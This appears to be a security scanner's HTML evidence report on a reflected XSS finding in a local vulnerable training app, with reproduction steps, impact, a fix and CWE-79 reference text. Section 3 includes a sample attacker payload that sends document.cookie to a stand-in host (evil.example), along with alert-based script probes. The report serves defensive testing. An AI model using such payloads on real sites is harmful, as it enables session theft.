@@ -1,0 +1,97 @@
+<!doctype html><html lang="en"><head>
+<!-- gc-theme -->
+<link rel="stylesheet" href="gc-theme.css">
+<meta charset="utf-8">
+<title>Reflected input in response (possible XSS) — Scan Suite+ evidence</title><style>
+:root{--bg:#0b0f14;--card:#121821;--line:#2a3341;--fg:#e6edf3;--dim:#93a4b8;--acc:#00ff8c;
+--crit:#ff4d4d;--high:#ff8c42;--med:#ffd166;--low:#57d1ff;--mono:Consolas,Menlo,monospace}
+*{box-sizing:border-box}
+body{background:var(--bg);color:var(--fg);font:14px/1.6 -apple-system,Segoe UI,Roboto,sans-serif;margin:0;padding:26px}
+.wrap{max-width:1080px;margin:0 auto}
+h1{font-size:21px;margin:0 0 6px}
+h2{font-size:14px;text-transform:uppercase;letter-spacing:.6px;color:var(--acc);margin:26px 0 8px;
+border-bottom:1px solid var(--line);padding-bottom:6px}
+.meta{color:var(--dim);font-size:12.5px}
+.banner{background:#2a1d00;border:1px solid #f0a500;color:#ffd88a;padding:9px 13px;border-radius:8px;
+font-size:12px;margin:14px 0}
+.badges{margin:12px 0}
+.badge{display:inline-block;padding:2px 10px;border-radius:20px;font-size:11.5px;margin-right:6px;
+border:1px solid var(--line);color:var(--dim)}
+.badge.sev{color:#0b0f14;font-weight:700;border:0}
+.sev-CRITICAL{background:var(--crit)}.sev-HIGH{background:var(--high)}.sev-MEDIUM{background:var(--med)}
+.sev-LOW{background:var(--low)}.sev-INFO{background:var(--dim)}
+.box{background:var(--card);border:1px solid var(--line);border-radius:10px;padding:14px;margin:10px 0}
+pre{background:#0d1117;border:1px solid var(--line);border-radius:8px;padding:12px;overflow:auto;
+font:12.5px/1.5 var(--mono);white-space:pre-wrap;word-break:break-word;margin:8px 0 0}
+code{font-family:var(--mono);background:#0d1117;border:1px solid var(--line);border-radius:4px;padding:1px 5px;font-size:12.5px}
+mark{background:#7a1010;color:#fff;padding:0 2px}
+table{width:100%;border-collapse:collapse;font-size:13px}
+th,td{text-align:left;padding:6px 8px;border-bottom:1px solid var(--line);vertical-align:top}
+th{color:var(--dim);font-size:11px;text-transform:uppercase;letter-spacing:.4px}
+ol,ul{padding-left:22px}
+img.shot{max-width:100%;border:1px solid var(--line);border-radius:8px;margin:8px 0}
+.two{display:flex;gap:12px;flex-wrap:wrap}.two>div{flex:1;min-width:300px}
+.bad-lbl{color:var(--crit);font-size:11px;text-transform:uppercase}
+.good-lbl{color:var(--acc);font-size:11px;text-transform:uppercase}
+.cwehead{font-size:14px;margin-bottom:2px}
+.cwemeta{color:var(--dim);font-size:11.5px;margin:4px 0}
+.cweext{color:var(--fg);opacity:.85;font-size:13px}
+.cwemit{color:var(--acc);font-size:11px;text-transform:uppercase;letter-spacing:.5px;margin-top:8px}
+.cwe-list{margin:0;padding-left:18px}
+.foot{margin-top:30px;color:#484f58;font-size:11.5px}
+</style></head><body><div class="wrap">
+<h1>Reflected input in response (possible XSS)</h1>
+<div class="meta">Scan Suite+ evidence dossier · finding #1 · target <code>http://127.0.0.1:8138</code> · generated 2026-09-30 21:44:54</div>
+<div class="banner">Authorized testing only — run against systems you own or have written permission to test. Probes are benign markers; nothing here modifies the target or executes attacker code.</div>
+<div class="badges"><span class="badge sev sev-HIGH">HIGH</span><span class="badge">confidence: verified</span><span class="badge">CWE-79</span><span class="badge">CVSS 6.1 MEDIUM</span></div>
+
+<h2>1 · Summary</h2>
+<div class="box">Input from the request is copied into the HTML response without encoding, so the browser treats attacker-controlled text as markup.<br><br>Reflected input in response (possible XSS) at <code>http://127.0.0.1:8138/xss?name=ssapwa8v%3C%22%27%3E</code></div>
+
+<h2>2 · Affected code — original text</h2>
+<div class="box"><div class="meta">Location: <code>http://127.0.0.1:8138/xss?name=ssapwa8v%3C%22%27%3E</code> · param name — the response text around the probe</div><pre>&lt;!doctype html&gt;&lt;html&gt;&lt;head&gt;&lt;meta charset=&#x27;utf-8&#x27;&gt;&lt;title&gt;VulnLab - XSS #1 - reflected&lt;/title&gt; &lt;/head&gt;&lt;body&gt;&lt;div class=&#x27;wrap&#x27;&gt;&lt;h1&gt;VulnLab&lt;/h1&gt;&lt;p style=&#x27;color:#6b7f92&#x27;&gt;local vulnerable-app lab - &lt;a href=&#x27;/&#x27;&gt;challenges&lt;/a&gt; &amp;middot; &lt;b&gt;&lt;a href=&#x27;/live&#x27;&gt;live stream&lt;/a&gt;&lt;/b&gt;&lt;/p&gt;&lt;div class=&#x27;card bad&#x27;&gt;&lt;b&gt;Reflected XSS - raw echo&lt;/b&gt;&lt;h2&gt;Hello, <mark>ssapwa8v&lt;&quot;&#x27;&gt;</mark>&lt;/h2&gt;&lt;form method=&#x27;get&#x27; action=&#x27;/xss&#x27;&gt;&lt;input name=&#x27;name&#x27; placeholder=&#x27;your name&#x27;&gt;&lt;button&gt;Say hello&lt;/button&gt;&lt;/form&gt;&lt;div class=&#x27;tip&#x27;&gt;Try the URL: &lt;code&gt;/xss?name=&amp;lt;script&amp;gt;alert(document.cookie)&amp;lt;/script&amp;gt;&lt;/code&gt;&lt;br&gt;Your browser executes it because the server sent it back as live HTML, not text.&lt;/div&gt;&lt;/div&gt;&lt;p class=&#x27;foot&#x27;&gt;Binds to 127.0.0.1 only. Learn here, not on the internet. No real targets, ever.&lt;/p&gt;&lt;/div&gt;&lt;/body&gt;&lt;/html&gt;</pre></div>
+
+<h2>3 · Exploit code (benign proof of concept)</h2>
+<div class="box"><div class="meta">What the probe sent — no live exploitation, just markers:</div>
+<pre>&lt;script&gt;alert(document.domain)&lt;/script&gt;   &lt;!-- what an attacker would send --&gt;
+ss&lt;rand&gt;&lt;&quot;&gt;&#x27;                                     &lt;!-- what the scan sent (benign) --&gt;</pre>
+<div class="meta" style="margin-top:12px">What an attacker would send instead:</div>
+<pre>GET /&lt;path&gt;?&lt;param&gt;=&lt;script&gt;document.location=&#x27;//evil.example/x?c=&#x27;+document.cookie&lt;/script&gt;
+Cookie: session=...            # the victim&#x27;s cookie is what gets stolen
+Host: &lt;target&gt;</pre>
+<div class="meta" style="margin-top:12px">Raw request:</div>
+<pre>GET http://127.0.0.1:8138/xss?name=ssapwa8v%3C%22%27%3E HTTP/1.1
+Host: 127.0.0.1:8138
+User-Agent: ScanSuite+ (authorized probe)
+Accept: */*
+
+(payload carried in the parameter shown in section 3)</pre>
+<div class="meta" style="margin-top:12px">Repeat it from a shell:</div>
+<pre>curl -sS -i http://127.0.0.1:8138/xss?name=ssapwa8v%3C%22%27%3E</pre></div>
+
+<h2>4 · How it was done</h2>
+<div class="box">A marker containing characters that survive no encoding transform (ss&lt;rand&gt;&lt;&quot;&gt;&#x27;) was sent in the parameter. The response contained that marker RAW, which escaped output could never do. A reflected payload into an HTML context is the flaw; the marker is benign by design.</div>
+
+<h2>5 · How to repeat it</h2>
+<div class="box"><ol><li>Request the affected URL with the parameter set to the PoC value.</li><li>View source (not the rendered page) and search for the marker text.</li><li>It appears as literal markup characters rather than &amp;lt;/&amp;gt; entities — that is the flaw.</li></ol></div>
+
+<h2>6 · What it does if exploited</h2>
+<div class="box">Script runs in the victim&#x27;s browser with the site&#x27;s origin: session cookies and CSRF tokens can be read, requests forged as the user, the login form replaced to harvest credentials, and internal pages fetched. A reflected parameter needs a victim to click a crafted link; a stored parameter fires for everyone who views the page.</div>
+
+<h2>7 · How to fix it</h2>
+<div class="box">Context-encode output and validate input; add a Content-Security-Policy.<div class="two"><div><div class="bad-lbl">vulnerable</div><pre>return &#x27;&lt;div&gt;&#x27; + request.args.get(&#x27;q&#x27;) + &#x27;&lt;/div&gt;&#x27;</pre></div><div><div class="good-lbl">fixed</div><pre>from markupsafe import escape
+return &#x27;&lt;div&gt;&#x27; + escape(request.args.get(&#x27;q&#x27;)) + &#x27;&lt;/div&gt;&#x27;</pre></div></div></div>
+
+<h2>8 · Screenshots</h2>
+<div class="box"><div class="meta">No screenshot for this finding — either the scan ran with capture disabled, or headless Chrome was unavailable. The code and request above are the evidence.</div></div>
+
+<h2>9 · Scoring &amp; references</h2>
+<div class="box"><table><tr><th>Field</th><th>Value</th></tr><tr><td>Finding class</td><td>xss</td></tr><tr><td>Where</td><td>http://127.0.0.1:8138/xss?name=ssapwa8v%3C%22%27%3E (param name)</td></tr><tr><td>Severity</td><td>HIGH</td></tr><tr><td>Confidence</td><td>verified</td></tr><tr><td>CWE</td><td>CWE-79 — https://cwe.mitre.org/data/definitions/79.html</td></tr><tr><td>CVSS v3.1</td><td>6.1 MEDIUM — CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N</td></tr><tr><td>Attack path</td><td>Run script in a victim&#x27;s session</td></tr><tr><td>Evidence</td><td>raw reflection: ...e&#x27;&gt;live stream&lt;/a&gt;&lt;/b&gt;&lt;/p&gt;&lt;div class=&#x27;card bad&#x27;&gt;&lt;b&gt;Reflected XSS - raw echo&lt;/b&gt;&lt;h2&gt;Hello, ssapwa8v&lt;&quot;&#x27;&gt;&lt;/h2&gt;&lt;form method=&#x27;get&#x27; action=&#x27;/xss&#x27;&gt;&lt;input name=&#x27;name&#x27; placeholder=&#x27;your name&#x27;&gt;&lt;button...</td></tr><tr><td>Note</td><td>—</td></tr></table></div>
+
+<h2>10 · CWE definition — what this weakness class actually is</h2>
+<div class="box"><div class="cwehead"><b>CWE-79</b> — Improper Neutralization of Input During Web Page Generation (&#x27;Cross-site Scripting&#x27;)</div><div class="cwemeta">abstraction: Base · status: Stable · likelihood of exploit: high</div><p>The product does not neutralize or incorrectly neutralizes user-controllable input before it is placed in output that is used as a web page that is served to other users.</p><p class="cweext">There are many variants of cross-site scripting, characterized by a variety of terms or involving different attack topologies. However, they all indicate the same fundamental weakness: improper neutralization of dangerous input between the adversary and a victim.</p><div class="cwemit">What MITRE says this causes if exploited</div><ul><li><b>Bypass Protection Mechanism, Read Application Data</b> — The most common attack performed with cross-site scripting involves the disclosure of private information stored in user cookies, such as session information. Typically, a malicious user will craft a client-side script, which -- when parsed by a web browser -- performs some activity on behalf of the</li><li><b>Execute Unauthorized Code or Commands</b> — In some circumstances it may be possible to run arbitrary code on a victim&#x27;s computer when cross-site scripting is combined with other flaws, for example, &quot;drive-by hacking.&quot;</li><li><b>Execute Unauthorized Code or Commands, Bypass Protection Mechanism, Read Application Data</b> — The consequence of an XSS attack is the same regardless of whether it is stored or reflected. The difference is in how the payload arrives at the server. XSS can cause a variety of problems for the end user that range in severity from an annoyance to complete account compromise. Some cross-site scri</li></ul><div class="cwemit">How to mitigate (MITRE, 12 measure(s))</div><ul><li>Architecture and Design — Libraries or Frameworks: Use a vetted library or framework that does not allow this weakness to occur or provides constructs that make this weakness easier to avoid [REF-1482]. Examples of libraries and frameworks that make it easier to generate properly encoded output include Microsoft&#x27;s Anti-XSS library, the OWASP ESAPI Encoding module, and Apache Wicket.</li><li>Implementation/Architecture and Design: Understand the context in which your data will be used and the encoding that will be expected. This is especially important when transmitting data between different components, or when generating outputs that can contain multiple encodings at the same time, such as web pages or multi-part mail messages. Study all expected communication protocols and data rep</li><li>Architecture and Design/Implementation — Attack Surface Reduction: Understand all the potential areas where untrusted inputs can enter your software: parameters or arguments, cookies, anything read from the network, environment variables, reverse DNS lookups, query results, request headers, URL components, e-mail, files, filenames, databases, and any external systems that provide data to the appli</li><li>Architecture and Design: For any security checks that are performed on the client side, ensure that these checks are duplicated on the server side, in order to avoid CWE-602. Attackers can bypass the client-side checks by modifying values after the checks have been performed, or by changing the client to remove the client-side checks entirely. Then, these modified values would be submitted to the </li><li>Architecture and Design — Parameterization: If available, use structured mechanisms that automatically enforce the separation between data and code. These mechanisms may be able to provide the relevant quoting, encoding, and validation automatically, instead of relying on the developer to provide this capability at every point where output is generated.</li><li>Implementation — Output Encoding: Use and specify an output encoding that can be handled by the downstream component that is reading the output. Common encodings include ISO-8859-1, UTF-7, and UTF-8. When an encoding is not specified, a downstream component may choose a different encoding, either by assuming a default encoding or automatically inferring which encoding is being used, which can be e</li></ul><div class="cwemeta"><a href="https://cwe.mitre.org/data/definitions/79.html" target="_blank">https://cwe.mitre.org/data/definitions/79.html</a></div></div>
+
+<div class="foot">Generated by Scan Suite+ · evidence is the scanner's own request/response, not a
+screen recording of a desktop · findings marked <em>likely</em> are static observations to confirm
+by hand.<br>Authorized testing only — run against systems you own or have written permission to test. Probes are benign markers; nothing here modifies the target or executes attacker code.</div>
+</div></body></html>
